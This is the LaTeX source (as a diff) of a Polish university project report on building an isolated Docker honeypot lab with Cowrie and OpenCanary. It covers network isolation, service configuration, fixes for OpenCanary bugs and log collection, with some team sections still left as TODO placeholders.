@@ -1,0 +1,724 @@
+\documentclass[12pt,a4paper]{article}
+
+%\usepackage[T1]{fontenc}
+\usepackage[polish]{babel}
+%\usepackage[utf8]{inputenc}
+\usepackage{lmodern}
+\selectlanguage{polish}
+\usepackage{graphicx}
+\usepackage{biblatex}
+\usepackage{csquotes}
+\addbibresource{bib.bib}
+
+\usepackage{booktabs}
+\usepackage{tabularx}
+\usepackage{float}
+\usepackage{xcolor}
+\usepackage{listings}
+\usepackage{seqsplit}
+\usepackage{tikz}
+\usetikzlibrary{positioning,arrows.meta,fit,backgrounds,calc}
+\usepackage[hidelinks]{hyperref}
+\setlength{\emergencystretch}{3em}
+\setcounter{biburllcpenalty}{7000}
+\setcounter{biburlucpenalty}{8000}
+
+\newcolumntype{Y}{>{\raggedright\arraybackslash}X}
+
+\definecolor{CyberBlue}{HTML}{2464AD}
+\definecolor{CyberNavy}{HTML}{173D70}
+\definecolor{CyberPale}{HTML}{E8F2FC}
+\definecolor{CyberRed}{HTML}{B23A3A}
+
+\lstset{
+  basicstyle=\ttfamily\footnotesize,
+  commentstyle=\color{gray}\itshape,
+  frame=single, rulecolor=\color{CyberBlue!40},
+  framesep=3pt, xleftmargin=4pt, xrightmargin=4pt,
+  showstringspaces=false, columns=fullflexible, keepspaces=true,
+  breaklines=true, aboveskip=8pt, belowskip=8pt,
+  extendedchars=true,
+  literate={ą}{{\k{a}}}1 {ć}{{\'c}}1 {ę}{{\k{e}}}1 {ł}{{\l{}}}1
+           {ń}{{\'n}}1 {ó}{{\'o}}1 {ś}{{\'s}}1 {ź}{{\'z}}1 {ż}{{\.z}}1
+           {Ą}{{\k{A}}}1 {Ć}{{\'C}}1 {Ę}{{\k{E}}}1 {Ł}{{\L{}}}1
+           {Ń}{{\'N}}1 {Ó}{{\'O}}1 {Ś}{{\'S}}1 {Ź}{{\'Z}}1 {Ż}{{\.Z}}1
+           {‘}{{`}}1 {’}{{'}}1
+}
+\renewcommand{\lstlistingname}{Listing}
+
+\tikzset{
+  box/.style={draw=CyberNavy, fill=CyberPale, rounded corners=3pt, thick,
+              align=center, font=\footnotesize, inner sep=4pt},
+  hot/.style={box, draw=CyberRed, fill=CyberRed!8},
+  ext/.style={box, draw=gray, fill=gray!10},
+  arr/.style={-{Stealth[length=2mm]}, thick, CyberNavy},
+  lbl/.style={font=\scriptsize, align=center}
+}
+
+% Pola do uzupełnienia
+\newcommand{\dou}{\textbf{[DO UZUPEŁNIENIA]}}
+\newcommand{\todobox}[2]{%
+  \par\medskip\noindent
+  \fcolorbox{CyberRed}{CyberRed!5}{\parbox{\dimexpr\linewidth-2\fboxsep-2\fboxrule\relax}{%
+    \small\textbf{\color{CyberRed}TODO -- #1}\par\smallskip #2}}%
+  \par\medskip}
+\newcommand{\sha}[1]{\texttt{\small\seqsplit{#1}}}
+
+\begin{document}
+
+
+\nocite{*}
+
+\pagenumbering{gobble}
+\clearpage
+\begin{figure}[h]
+\centering
+\includegraphics{media/ps-logo.png}
+\end{figure}
+\hspace{3cm}
+\begin{center}Dokumentacja projektowa\end{center}
+\begin{center}CYBER 2026/2027\end{center}
+\hspace{3cm}
+\begin{center}\large\textbf{Cyberbezpieczeństwo}\end{center}
+\begin{center}Budowa honeypota w odizolowanym laboratorium\end{center}
+\hspace{7cm}
+\begin{flushright}Kierunek: Informatyka
+\end{flushright}
+\begin{flushright}Członkowie zespołu:
+\par
+\textit{Dawid Pągowski}
+\par
+\textit{OSOBA 2}
+\par
+\textit{OSOBA 3}
+\end{flushright}
+\vfill
+\begin{center}Gliwice, 2026/2027\end{center}
+
+\newpage
+\pagenumbering{arabic}
+\tableofcontents
+
+% =====================================================================
+\newpage
+\section{Wprowadzenie}
+
+\subsection{Cel projektu}
+Celem projektu było zrealizowanie tematu "6.1. Budowa honeypota w odizolowanym laboratorium". Rezultatem było zbudowanie honeypota działającego w odizolowanej sieci z kilku komponentów, przeprowadzenie ataków i analiza logów.
+
+W ramach projektu zbudowano laboratorium złożone z trzech kontenerów
+uruchamianych przez Dockera w wewnętrznej sieci bez dostępu do internetu:
+\begin{itemize}
+  \item \textbf{Cowrie}~\cite{cowrie_docs}, czyli średniointerakcyjny honeypot SSH/Telnet
+        udający serwer Linux,
+  \item \textbf{OpenCanary}~\cite{opencanary_docs}, czyli niskointerakcyjny honeypot udający
+        stację Windows (FTP, HTTP, MSSQL, RDP),
+  \item \textbf{kontener atakującego}, jedyne źródło ruchu w sieci, z narzędziami
+        \texttt{nmap}, \texttt{hydra}, \texttt{sshpass}, \texttt{lftp}, \texttt{tsql} i \texttt{curl}.
+\end{itemize}
+
+\subsection{Zespół projektowy}
+
+\begin{table}[H]
+\centering
+\small
+\begin{tabularx}{\linewidth}{@{}p{2.8cm}p{3.4cm}Y@{}}
+\toprule
+\textbf{Imię i nazwisko} & \textbf{Rola w projekcie} & \textbf{Zadania projektowe} \\
+\midrule
+Dawid Pągowski & architekt i administrator środowiska &
+  projekt architektury, plik \texttt{compose.yaml}, konfiguracja Cowrie i OpenCanary,
+  izolacja sieci, zbieranie logów, testy funkcjonalne, rozwiązywanie problemów,
+  demonstracja \\
+\addlinespace
+OSOBA 2 & do ustalenia (zadanie A lub B) & \dou{} (zadanie A: scenariusze ataków,
+  albo zadanie B: analiza zdarzeń; zob. rozdz.~\ref{sec:zadA} i~\ref{sec:zadB}) \\
+\addlinespace
+OSOBA 3 & do ustalenia (zadanie A lub B) & \dou{} (zadanie, którego nie wybrała OSOBA 2) \\
+\bottomrule
+\end{tabularx}
+\caption{Skład zespołu i podział zadań}
+\end{table}
+
+% =====================================================================
+\newpage
+\section{Założenia projektowe}
+
+\subsection{Problem}
+Honeypot to zasób, który jest tworzony specjalnie do tego, żeby został zaatakowany. Nie pełni żadnej prawdziwej funkcji dla normalnych użytkowników, przez co jakakolwiek interakcja z nim jest uznawana za podejrzaną. Pozwala to na wykrywanie atakujących infrastrukturę bez potrzeby oddzielania bezpiecznego ruchu od szkodliwego.
+
+Wdrożenie honeypota stwarza dwa główne problemy. Pierwszy z nich to \textbf{ryzyko}. Zasób stworzony umyślnie jako cel ataku może działać jako pośrednik następnych ataków. Z tego powodu izolacja takiego zasobu jest niezbędna. Drugi to \textbf{wiarygodność zgłoszeń}. W zależności od złożoności implementacji honeypota, istnieją różne metody ich wykrywania. Przykładowo, w laboratorium jeden z serwerów ma baner SSH od razu zdradzający usługę.
+
+\subsection{Zakres}
+\textbf{W zakresie:} definicja środowiska (\texttt{compose.yaml}, pliki
+\texttt{Containerfile}), konfiguracja dwóch honeypotów, kontener atakującego
+z~narzędziami zainstalowanymi przy budowie obrazu, utrwalanie logów na hoście,
+testy funkcjonalne, scenariusze ataków (zadanie A) i analiza zdarzeń (zadanie B).
+
+\textbf{Poza zakresem:} wystawienie honeypota do internetu i zbieranie prawdziwego
+ruchu, honeypoty wysokointerakcyjne, emulacja SMB (wymagałaby pełnej Samby, zob.
+rozdz.~\ref{sec:ograniczenia}), integracja z systemem SIEM.
+
+\subsection{Plan realizacji}
+\begin{table}[H]
+\centering
+\small
+\begin{tabularx}{\linewidth}{@{}rYp{3.6cm}@{}}
+\toprule
+\textbf{Etap} & \textbf{Zakres} & \textbf{Odpowiedzialny} \\
+\midrule
+1 & Projekt architektury, wybór honeypotów i silnika kontenerów & Dawid Pągowski \\
+2 & \texttt{compose.yaml}, obrazy OpenCanary i atakującego, sieć \texttt{labnet} & Dawid Pągowski \\
+3 & Konfiguracja Cowrie (baner, \texttt{userdb.txt}) i OpenCanary (usługi, skórka HTTP) & Dawid Pągowski \\
+4 & Testy funkcjonalne, usuwanie problemów, utrwalenie logów & Dawid Pągowski \\
+5 & Powtarzalne scenariusze ataków (\texttt{attack.sh}) & OSOBA 2 / OSOBA 3 (zadanie A) \\
+6 & Skrypt analityczny, wykresy, mapowanie na MITRE ATT\&CK & OSOBA 2 / OSOBA 3 (zadanie B) \\
+7 & Dokumentacja i demonstracja & cały zespół \\
+\bottomrule
+\end{tabularx}
+\caption{Etapy realizacji projektu}
+\end{table}
+
+\subsection{Środowisko}
+\begin{table}[H]
+\centering
+\small
+\begin{tabularx}{\linewidth}{@{}p{4.2cm}Y@{}}
+\toprule
+\textbf{Element} & \textbf{Wersja / opis} \\
+\midrule
+Silnik kontenerów & Docker Engine 29.10.2, Docker Compose v5.8.1; testy na Debianie 13~\cite{docker_engine} \\
+Cowrie & obraz \texttt{docker.io/cowrie/cowrie:latest}, wersja v3.1.12 (etykieta obrazu) na bazie \texttt{distroless/python3-debian13}~\cite{cowrie_github} \\
+OpenCanary & 0.9.10 (pakiet \texttt{pip}), obraz budowany z \texttt{python:3.12-slim}~\cite{opencanary_github} \\
+Kontener atakującego & Alpine 3.20.10, Nmap 7.95~\cite{nmap_man}, Hydra 9.5~\cite{hydra}, curl 8.14.1, \texttt{sshpass}, \texttt{lftp}, FreeTDS (\texttt{tsql}) \\
+\bottomrule
+\end{tabularx}
+\end{table}
+
+\subsection{Kryteria sukcesu}
+\begin{enumerate}
+  \item[K1.] Każdy scenariusz ataku generuje co najmniej jedno zdarzenie w logach.
+  \item[K2.] Liczba prób logowania wykonanych przez \texttt{hydra} jest równa liczbie
+        wpisów \texttt{cowrie.login.failed} i \texttt{cowrie.login.success} z tego przebiegu,
+        czyli każda próba została zapisana.
+  \item[K3.] Test łączności wychodzącej z kontenera atakującego
+        (\texttt{curl -m 5 https://example.com}) kończy się niepowodzeniem połączenia.
+  \item[K4.] Skrypt analityczny (zadanie B) generuje z logów raport z tabelami i wykresami.
+\end{enumerate}
+
+\todobox{OSOBA 2 / OSOBA 3: kryteria sukcesu}{%
+\begin{itemize}
+  \item Zadanie A: dopisać pełną listę scenariuszy z \texttt{attack.sh}, do której odnosi się K1
+        (rekonesans \texttt{-sT}/\texttt{-sS}, brute force SSH, sesja po włamaniu, FTP, HTTP, MSSQL, RDP,
+        fingerprinting).
+  \item Zadanie B: doprecyzować K4 (jakie tabele i wykresy, w jakim formacie raport, np. PNG + CSV),
+        a następnie ocenić spełnienie K1 i K4.
+\end{itemize}}
+
+% =====================================================================
+\newpage
+\section{Realizacja projektu}
+
+\subsection{Architektura}
+Laboratorium składa się z trzech kontenerów połączonych wspólną siecią
+\texttt{labnet} (10.66.0.0/24) o stałych adresach IP. Rysunek~\ref{fig:arch}
+przedstawia przepływ ruchu, odcięcie od świata zewnętrznego oraz miejsce zapisu logów.
+
+\begin{figure}[H]
+\centering
+\begin{tikzpicture}[node distance=6mm]
+  % kontenery
+  \node[box, text width=4.3cm] (att) at (0,0)
+    {\textbf{hp-attacker}\\ \texttt{attacker}, 10.66.0.100\\ Alpine 3.20: nmap, hydra, sshpass,\\ lftp, tsql, curl\\ \scriptsize\texttt{cap\_add: NET\_RAW, NET\_ADMIN}};
+  \node[hot, text width=4.1cm] (cow) at (-3.3,-3.6)
+    {\textbf{hp-cowrie}\\ \texttt{srv-backup01}, 10.66.0.10\\ \enquote{Linux}: SSH 22, Telnet 23};
+  \node[hot, text width=4.1cm] (oc) at (3.3,-3.6)
+    {\textbf{hp-opencanary}\\ \texttt{WS-KSIEG-01}, 10.66.0.20\\ \enquote{Windows}: FTP 21, HTTP 80,\\ MSSQL 1433, RDP 3389};
+
+  \draw[arr] (att.south) -- node[lbl, above left, pos=0.45] {ruch kontrolowany} (cow.north);
+  \draw[arr] (att.south) -- (oc.north);
+
+  % sieć labnet
+  \begin{scope}[on background layer]
+    \node[draw=CyberBlue, dashed, thick, rounded corners=6pt, fill=CyberBlue!3,
+          inner sep=8pt, fit=(att)(cow)(oc)] (labnet) {};
+  \end{scope}
+  \node[lbl, text=CyberBlue, anchor=north] at ([yshift=-1pt]labnet.south) {\textbf{sieć labnet} 10.66.0.0/24, \texttt{internal: true}};
+
+  % logi na hoście
+  \node[box, text width=4.1cm, below=1.5cm of cow] (lc)
+    {\texttt{logs/cowrie/}\\ \texttt{log/cowrie.json}\\ \texttt{lib/tty/}, \texttt{lib/downloads/}};
+  \node[box, text width=4.1cm, below=1.5cm of oc] (lo)
+    {\texttt{logs/opencanary/}\\ \texttt{opencanary.log}};
+  \draw[arr, dashed] (cow.south |- labnet.south) -- node[lbl, left] {wolumen} (lc.north);
+  \draw[arr, dashed] (oc.south |- labnet.south) -- node[lbl, right] {wolumen} (lo.north);
+
+  % host
+  \begin{scope}[on background layer]
+    \node[draw=gray, thick, rounded corners=8pt, inner sep=10pt,
+          fit=(labnet)(lc)(lo)] (host) {};
+  \end{scope}
+  \node[lbl, text=gray!60!black, anchor=north] at (host.south) {\textbf{Host}: Docker Engine + Docker Compose (katalog \texttt{honeypot-lab/})};
+
+  % świat zewnętrzny
+  \node[ext, text width=2.8cm, above=1.2cm of host.north west, anchor=south west] (inet) {Internet};
+  \node[ext, text width=2.8cm, above=1.2cm of host.north east, anchor=south east] (lan) {sieć hosta / LAN};
+  \draw[thick, CyberRed, -{Stealth[length=2mm]}] (att.north west) -- node[pos=0.55, fill=white, inner sep=1pt, font=\bfseries\large]{$\times$} (inet.south);
+  \draw[thick, CyberRed, -{Stealth[length=2mm]}] (att.north east) -- node[pos=0.55, fill=white, inner sep=1pt, font=\bfseries\large]{$\times$} (lan.south);
+  \node[lbl, text=CyberRed, anchor=south] at ($(inet.south)!0.5!(lan.south)$) {brak trasy (\texttt{internal}) i brak \texttt{ports:}};
+\end{tikzpicture}
+\caption{Architektura laboratorium}
+\label{fig:arch}
+\end{figure}
+
+\paragraph{Dlaczego dwa honeypoty.}
+Cowrie i OpenCanary uzupełniają się. Cowrie emuluje powłokę Linuksa, więc rejestruje
+nie tylko logowania, ale też komendy, nagrania sesji (TTY) i przesłane pliki,
+czyli działania po przejęciu konta. OpenCanary emuluje wiele usług typowych dla
+stacji i serwerów Windows przy niewielkim koszcie, ale rejestruje tylko próby
+połączenia i logowania. Razem tworzą małą \enquote{sieć firmową} z serwerem kopii
+zapasowych (\texttt{srv-backup01}) i stacją księgowości (\texttt{WS-KSIEG-01}),
+co pozwala testować zarówno rekonesans, jak i ataki na różne protokoły.
+
+\subsection{Narzędzia}
+\begin{table}[H]
+\centering
+\small
+\begin{tabularx}{\linewidth}{@{}p{3.2cm}Y@{}}
+\toprule
+\textbf{Narzędzie} & \textbf{Zastosowanie w projekcie} \\
+\midrule
+Docker, Docker Compose~\cite{docker_compose} & uruchomienie i izolacja kontenerów, sieć \texttt{labnet} \\
+Cowrie~\cite{cowrie_docs} & honeypot SSH/Telnet, log JSON, nagrania TTY, przechwytywanie plików \\
+OpenCanary~\cite{opencanary_docs} & honeypot FTP/HTTP/MSSQL/RDP, log JSON \\
+Nmap~\cite{nmap_man} & skanowanie portów i wersji usług, skrypt NSE \texttt{rdp-ntlm-info}~\cite{nmap_rdp_ntlm} \\
+THC-Hydra~\cite{hydra} & słownikowy atak na hasła SSH \\
+sshpass, OpenSSH (\texttt{ssh}, \texttt{scp}) & sesja po \enquote{włamaniu}, przesłanie pliku \\
+lftp, tsql (FreeTDS), curl & próby logowania do FTP, MSSQL i panelu HTTP \\
+jq & liczenie statystyk z logów JSON \\
+\bottomrule
+\end{tabularx}
+\caption{Wykorzystane narzędzia}
+\end{table}
+
+\subsection{Konfiguracja i implementacja}
+Repozytorium \texttt{honeypot-lab/} ma następującą strukturę:
+\begin{lstlisting}
+compose.yaml                     # definicja sieci i trzech serwisów
+cowrie/userdb.txt                # konta akceptowane przez Cowrie
+opencanary/Containerfile         # obraz OpenCanary + poprawka skórki HTTP
+opencanary/opencanary.conf       # usługi i banery "Windows"
+attacker/Containerfile           # obraz z narzędziami atakującego
+attacker/wordlists/{users,passwords}.txt
+logs/cowrie/{log,lib/downloads,lib/tty}, logs/opencanary   # logi na hoście
+README.md                        # instrukcja uruchomienia i test dymny
+\end{lstlisting}
+
+\subsubsection{Sieć \texttt{labnet}}
+\begin{lstlisting}[caption={Definicja sieci w \texttt{compose.yaml}}]
+networks:
+  labnet:
+    internal: true
+    driver_opts:
+      com.docker.network.bridge.gateway_mode_ipv4: isolated
+    ipam:
+      config:
+        - subnet: 10.66.0.0/24
+\end{lstlisting}
+Opcja \texttt{internal: true} tworzy sieć bez bramy wyjściowej: kontenery widzą się
+nawzajem, ale nie mają trasy do internetu~\cite{docker_bridge}. Sama ta opcja nie odcina
+jednak hosta: Docker nadaje mostowi adres (tu 10.66.0.1), przez który kontenery dosięgają
+usług hosta. Tryb \texttt{gateway\_mode\_ipv4: isolated} sprawia, że most nie dostaje adresu,
+więc ruch między kontenerami a hostem jest niemożliwy w obie strony~\cite{docker_gateway}
+(rozdz.~\ref{sec:problemy}). Razem z brakiem publikowanych portów jest to główny mechanizm
+izolacji laboratorium i zapewnienia \enquote{kontrolowanych źródeł ruchu}. Stałe adresy (\texttt{ipv4\_address})
+ułatwiają analizę logów, bo każdy adres jednoznacznie wskazuje rolę hosta.
+Izolację potwierdza test z kontenera atakującego (kryterium K3):
+\begin{lstlisting}
+attacker:~# curl -m 5 https://example.com || echo "OK: brak internetu"
+curl: (6) Could not resolve host: example.com
+OK: brak internetu
+\end{lstlisting}
+
+\subsubsection{Cowrie: \enquote{serwer Linux} \texttt{srv-backup01}}
+\begin{lstlisting}[caption={Serwis \texttt{cowrie} w \texttt{compose.yaml}}]
+cowrie:
+  image: docker.io/cowrie/cowrie:latest
+  container_name: hp-cowrie
+  hostname: srv-backup01
+  networks:
+    labnet:
+      ipv4_address: 10.66.0.10
+  user: "${LAB_UID:-1000}:${LAB_GID:-1000}"
+  sysctls:
+    net.ipv4.ip_unprivileged_port_start: "0"
+  environment:
+    COWRIE_HONEYPOT_HOSTNAME: srv-backup01
+    COWRIE_SSH_LISTEN_ENDPOINTS: "tcp:22:interface=0.0.0.0"
+    COWRIE_SSH_VERSION: "SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.5"
+    COWRIE_TELNET_ENABLED: "yes"
+    COWRIE_TELNET_LISTEN_ENDPOINTS: "tcp:23:interface=0.0.0.0"
+  volumes:
+    - ./cowrie/userdb.txt:/cowrie/cowrie-git/etc/userdb.txt:ro,Z
+    - ./logs/cowrie/log:/cowrie/cowrie-git/var/log/cowrie:Z
+    - ./logs/cowrie/lib:/cowrie/cowrie-git/var/lib/cowrie:Z
+  restart: unless-stopped
+\end{lstlisting}
+Najważniejsze ustawienia:
+\begin{itemize}
+  \item \textbf{Konfiguracja przez zmienne środowiskowe.} Zmienne o nazwach
+        \texttt{COWRIE\_<SEKCJA>\_<KLUCZ>} nadpisują odpowiednie wpisy w \texttt{cowrie.cfg}~\cite{cowrie_docs}, więc nie
+        trzeba utrzymywać własnej kopii pliku konfiguracyjnego.
+  \item \textbf{Baner SSH} udaje aktualny serwer Ubuntu zamiast domyślnego banera Cowrie:\\
+        \texttt{SSH-2.0-OpenSSH\_9.6p1 Ubuntu-3ubuntu13.5}.
+  \item \textbf{Porty 22 i 23 zamiast domyślnych 2222/2223.} Proces Cowrie działa jako
+        nieuprzywilejowany użytkownik. Ustawienie\\
+        \texttt{net.ipv4.ip\_unprivileged\_port\_start=0}\\ obowiązuje tylko w przestrzeni
+        sieciowej kontenera i pozwala mu nasłuchiwać na portach poniżej 1024 bez
+        dodatkowych uprawnień i bez przekierowań portów.
+  \item \textbf{\texttt{user: "\$\{LAB\_UID:-1000\}:\$\{LAB\_GID:-1000\}"}} uruchamia Cowrie
+        z UID i GID użytkownika hosta (domyślnie 1000) zamiast wbudowanego UID 999. Cowrie
+        może dzięki temu pisać do katalogów \texttt{logs/}, a pliki należą na hoście do
+        zwykłego użytkownika (rozdz.~\ref{sec:problemy}).
+  \item \textbf{Wolumeny} \texttt{var/log/cowrie} (log JSON) oraz \texttt{var/lib/cowrie}
+        (nagrania TTY, przechwycone pliki, klucze hosta) są montowane z katalogu
+        \texttt{logs/}, więc dane przetrwają usunięcie kontenera.
+\end{itemize}
+
+\begin{lstlisting}[caption={\texttt{cowrie/userdb.txt}}]
+# Format: login:x:haslo   (! = odrzuc, * = dowolne haslo)
+root:x:!*
+admin:x:Backup2024!
+\end{lstlisting}
+Domyślna baza kont Cowrie akceptuje wiele haseł dla \texttt{root}. Własny
+\texttt{userdb.txt} zawsze odrzuca konto \texttt{root} i przyjmuje tylko jedną parę
+\texttt{admin}~/~\texttt{Backup2024!}. Dzięki temu atak słownikowy ma mierzalny wynik:
+dokładnie jedno trafienie wśród znanej liczby prób.
+
+\subsubsection{OpenCanary: \enquote{stacja Windows} \texttt{WS-KSIEG-01}}
+Obraz OpenCanary budujemy samodzielnie na bazie \texttt{python:3.12-slim}, co pozwala
+dołączyć poprawkę skórki HTTP (rozdz.~\ref{sec:problemy}):
+\begin{lstlisting}[caption={\texttt{opencanary/Containerfile}}]
+FROM docker.io/library/python:3.12-slim
+
+RUN apt-get update \
+ && apt-get install -y --no-install-recommends build-essential libffi-dev libssl-dev \
+ && pip install --no-cache-dir opencanary \
+ && apt-get purge -y build-essential \
+ && apt-get autoremove -y \
+ && rm -rf /var/lib/apt/lists/*
+
+# Bug w opencanary 0.9.10: skorka basicLogin nie ma redirect.html, wiec "GET /" konczy sie 500.
+RUN SKIN=$(python -c "import opencanary.modules, os; print(os.path.join(os.path.dirname(opencanary.modules.__file__), 'data/http/skin'))") \
+ && [ -f "$SKIN/basicLogin/redirect.html" ] || cp "$SKIN/nasLogin/redirect.html" "$SKIN/basicLogin/redirect.html"
+
+# Bug w opencanary 0.9.10: haslo MSSQL nie trafia do logu (ord() na int i .decode() na str,
+# wyjatek wyciszany przez "except Exception: pass"). Dekodujemy bajty -> bytes -> utf-16.
+RUN F=$(python -c "import opencanary.modules, os; print(os.path.join(os.path.dirname(opencanary.modules.__file__), 'mssql.py'))") \
+ && sed -i 's/_fdata = "".join(map(decodePassChar, _fdata))/_fdata = bytes(ord(decodePassChar(chr(b))) for b in _fdata)/' "$F" \
+ && ! grep -q 'join(map(decodePassChar' "$F"
+
+RUN mkdir -p /var/log/opencanary /etc/opencanaryd
+
+CMD ["opencanaryd", "--dev"]
+\end{lstlisting}
+Kompilator jest usuwany po instalacji, żeby zmniejszyć obraz. Opcja \texttt{--dev}
+uruchamia demona na pierwszym planie, co jest wymagane w kontenerze.
+
+\begin{lstlisting}[caption={Fragment \texttt{opencanary/opencanary.conf} (usługi)}]
+"device.node_id": "WS-KSIEG-01",
+"ftp.enabled": true,    "ftp.port": 21,    "ftp.banner": "Microsoft FTP Service",
+"http.enabled": true,   "http.port": 80,   "http.banner": "Microsoft-IIS/10.0",
+"http.skin": "basicLogin",
+"http.log_redirect_request": true,
+"rdp.enabled": true,    "rdp.port": 3389,
+"mssql.enabled": true,  "mssql.port": 1433, "mssql.version": "2012",
+"smb.enabled": false,   "ssh.enabled": false, "telnet.enabled": false,
+"mysql.enabled": false, "portscan.enabled": false
+\end{lstlisting}
+Banery FTP (\enquote{Microsoft FTP Service}) i HTTP (\texttt{Microsoft-IIS/10.0}) oraz wersja
+MSSQL 2012 są spójne z profilem stacji Windows~\cite{opencanary_config}. SSH i Telnet
+są wyłączone, bo obsługuje je Cowrie. Moduł \texttt{portscan} działa przez reguły
+\texttt{iptables} z logowaniem pakietów, co wymaga dostępu do zapory i logów jądra
+hosta, więc jest wyłączony. \textbf{SMB świadomie pominięto}:
+w OpenCanary moduł SMB nie emuluje protokołu, tylko czyta log audytu z~prawdziwego
+serwera Samby, co wymagałoby zainstalowania i skonfigurowania Samby w kontenerze.
+Logger zapisuje zdarzenia jako JSON (jeden obiekt w wierszu) na standardowe wyjście
+i do pliku \texttt{/var/log/opencanary/opencanary.log} zamontowanego z hosta.
+
+\subsubsection{Kontener atakującego}
+\begin{lstlisting}[caption={\texttt{attacker/Containerfile} i fragment \texttt{compose.yaml}}]
+FROM docker.io/library/alpine:3.20
+# Narzedzia instalowane przy budowie - w sieci labnet kontener nie ma juz internetu.
+RUN apk add --no-cache \
+      bash nmap nmap-scripts hydra curl openssh-client sshpass \
+      busybox-extras lftp freetds python3
+
+# compose.yaml
+attacker:
+  ...
+  networks:
+    labnet:
+      ipv4_address: 10.66.0.100
+  cap_add:
+    - NET_RAW
+    - NET_ADMIN
+  volumes:
+    - ./attacker/wordlists:/wordlists:ro,Z
+  command: ["sleep", "infinity"]
+\end{lstlisting}
+Narzędzia są instalowane podczas budowy obrazu, gdy builder ma jeszcze dostęp do
+sieci. Po uruchomieniu w \texttt{labnet} kontener nie może już niczego pobrać.
+Słowniki (6 loginów, 8 haseł, wśród nich poprawne \texttt{Backup2024!}) są montowane
+tylko do odczytu. Uprawnienie \texttt{NET\_RAW} (surowe gniazda, potrzebne do skanów SYN
+\texttt{nmap -sS}) Docker nadaje domyślnie; \texttt{cap\_add} zapisuje je jawnie.
+
+\subsubsection{Zbieranie logów}
+Oba honeypoty zapisują logi w formacie JSON lines, czyli jeden obiekt JSON w wierszu,
+co pozwala przetwarzać je narzędziem \texttt{jq} lub
+biblioteką \texttt{pandas}.
+\begin{itemize}
+  \item \textbf{Cowrie} (\texttt{logs/cowrie/log/cowrie.json}): typ zdarzenia w polu
+        \texttt{eventid}~\cite{cowrie_output}, np. \texttt{cowrie.login.failed},
+        \texttt{cowrie.login.success}, \texttt{cowrie.command.input},
+        \texttt{cowrie.session.file\_upload}. Każde zdarzenie zawiera \texttt{timestamp} (UTC),
+        \texttt{src\_ip}, \texttt{src\_port}, \texttt{dst\_port}, identyfikator \texttt{session}
+        oraz pola zależne od typu (\texttt{username}, \texttt{password}, \texttt{input},
+        \texttt{shasum}). Nagrania sesji trafiają do \texttt{lib/tty/}, a przesłane pliki
+        do \texttt{lib/downloads/} pod nazwą równą ich skrótowi SHA-256.
+  \item \textbf{OpenCanary} (\texttt{logs/opencanary/opencanary.log}): typ zdarzenia
+        w polu liczbowym \texttt{logtype}, a dane w obiekcie \texttt{logdata}. Typy
+        występujące w projekcie (wartości odczytane ze stałych \texttt{LoggerBase}
+        w zainstalowanej wersji 0.9.10): 1001 komunikat usługi, 2000 logowanie FTP,
+        3000 HTTP GET, 3001 logowanie HTTP (POST), 3003 przekierowanie HTTP,
+        9001 logowanie MSSQL (SQL auth), 14001 połączenie RDP.
+\end{itemize}
+
+\begin{lstlisting}[caption={Podgląd logu Cowrie na żywo (z \texttt{README.md})}]
+tail -f logs/cowrie/log/cowrie.json | jq -c \
+  '{t:.timestamp,e:.eventid,src:.src_ip,u:.username,p:.password,cmd:.input}'
+\end{lstlisting}
+
+\subsubsection{Uruchomienie}
+\begin{lstlisting}[caption={Uruchomienie i reset środowiska}]
+docker compose up -d --build      # budowa obrazow i start
+docker compose ps
+docker compose exec attacker bash # powloka atakujacego
+
+docker compose down               # zatrzymanie
+./clear-logs.sh                   # reset danych (usuwa pliki z logs/, zostawia .gitkeep)
+\end{lstlisting}
+
+\subsection{Problemy napotkane i rozwiązane}\label{sec:problemy}
+
+\paragraph{1. Cowrie nie zapisuje logów, SSH się nie uruchamia.}
+Obraz Cowrie działa jako użytkownik o UID 999, a katalogi \texttt{logs/} montowane z hosta
+należą do użytkownika hosta (zwykle UID 1000). Cowrie nie mógł więc zapisać kluczy hosta SSH:
+\begin{lstlisting}
+builtins.PermissionError: [Errno 13] Permission denied: 'var/lib/cowrie/ssh_host_rsa_key.pub'
+\end{lstlisting}
+Skutkiem był brak usługi SSH na porcie 22 (działał tylko Telnet) i brak pliku
+\texttt{cowrie.json}. Zmiana właściciela katalogów (\texttt{chown 999}) wymagałaby od każdego
+użytkownika dodatkowego kroku z \texttt{sudo}. Zamiast tego serwis uruchamia Cowrie
+z UID i GID użytkownika hosta (\texttt{user:} w \texttt{compose.yaml}, domyślnie
+\texttt{1000:1000}, nadpisywalne zmiennymi \texttt{LAB\_UID}/\texttt{LAB\_GID})~\cite{docker_compose_services}.
+Cowrie nie potrzebuje do działania konkretnego UID, a pliki w \texttt{logs/} należą od razu
+do użytkownika hosta.
+
+\paragraph{2. Kontenery w sieci \texttt{internal} dosięgają usług hosta.}
+Test z kontenera atakującego pokazał, że mimo \texttt{internal: true} łączy się on z serwerem
+SSH hosta pod adresem mostu 10.66.0.1, a host łączy się z honeypotami. Docker w sieci
+wewnętrznej nadaje mostowi adres, a usługi hosta nasłuchujące na \texttt{0.0.0.0} są pod nim
+dostępne~\cite{docker_gateway}. Rozwiązanie: opcja sieci
+\texttt{com.docker.network.bridge.gateway\_mode\_ipv4: isolated}, przy której most nie dostaje
+adresu. Po zmianie z kontenera atakującego nie da się połączyć ani z 10.66.0.1:22, ani
+z~adresem hosta w sieci LAN, a host nie dociera do 10.66.0.20:80. Łączność z internetem
+nadal jest zablokowana (\texttt{curl: (6) Could not resolve host}).
+
+\paragraph{3. HTTP 500 na \texttt{GET /} w OpenCanary.}
+W OpenCanary 0.9.10 żądanie \texttt{GET /} jest przekierowywane przez metodę
+\texttt{\_redirect\_to()} w \texttt{modules/http.py}, która czyta plik \texttt{redirect.html}
+ze skórki. Skórka \texttt{basicLogin} tego pliku nie zawiera, więc serwer zgłaszał
+\texttt{FileNotFoundError} i odpowiadał kodem 500. Prawdziwy IIS tak się nie zachowuje,
+a sama usługa była przez to łatwa do zdemaskowania. Rozwiązanie (listing obrazu
+OpenCanary): podczas budowy obrazu brakujący plik jest kopiowany ze skórki
+\texttt{nasLogin}. Dodatkowo włączono \texttt{http.log\_redirect\_request}, żeby samo
+wejście na stronę główną było rejestrowane jako zdarzenie 3003. Skuteczność poprawki
+widać w logu z przebiegu testów (\texttt{logs-testy.zip}): żądania \texttt{GET /} wysłane przez skan
+\texttt{nmap -sV} (12:19:01 i 12:19:36 UTC, \texttt{USERAGENT: "<not supplied>"}) oraz przez
+\texttt{curl} (12:19:49, \texttt{USERAGENT: "curl/8.14.1"}) zostały zapisane jako zdarzenia
+3003 (\texttt{PATH: "/"}).
+
